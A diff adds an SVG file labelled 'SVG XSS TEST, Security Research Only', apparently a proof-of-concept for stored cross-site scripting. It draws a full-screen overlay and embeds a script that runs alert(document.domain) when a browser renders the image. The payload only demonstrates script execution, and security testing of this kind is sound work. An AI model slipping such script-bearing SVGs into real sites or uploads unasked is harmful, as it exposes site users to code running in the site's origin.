@@ -1,0 +1,43 @@
+<?xml version="1.0" standalone="no"?>
+<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">
+<svg xmlns="http://www.w3.org/2000/svg" width="100%" height="100%" viewBox="0 0 800 600" style="position:fixed;top:0;left:0;width:100vw;height:100vh;">
+  <defs>
+    <style>
+      @keyframes fadeIn {
+        from { opacity: 0; transform: translateY(-20px); }
+        to { opacity: 1; transform: translateY(0); }
+      }
+      @keyframes pulse {
+        0%, 100% { opacity: 1; }
+        50% { opacity: 0.5; }
+      }
+      .title {
+        animation: fadeIn 1s ease-out, pulse 2s ease-in-out infinite;
+      }
+      .subtitle {
+        animation: fadeIn 1.5s ease-out;
+      }
+      .glow {
+        filter: drop-shadow(0 0 10px #00ff00);
+      }
+    </style>
+  </defs>
+
+  <rect width="100%" height="100%" fill="#0a0a0a"/>
+
+  <g transform="translate(400, 300)">
+    <text class="title glow" x="0" y="-40" font-family="monospace" font-size="48" font-weight="bold" fill="#00ff00" text-anchor="middle">
+      SVG XSS TEST
+    </text>
+    <text class="subtitle" x="0" y="20" font-family="monospace" font-size="20" fill="#888" text-anchor="middle">
+      Security Research Only
+    </text>
+    <text class="subtitle" x="0" y="60" font-family="monospace" font-size="16" fill="#444" text-anchor="middle">
+      When you see a good move, look for a better one.
+    </text>
+  </g>
+
+  <script type="text/javascript">
+    alert(document.domain);
+  </script>
+</svg>
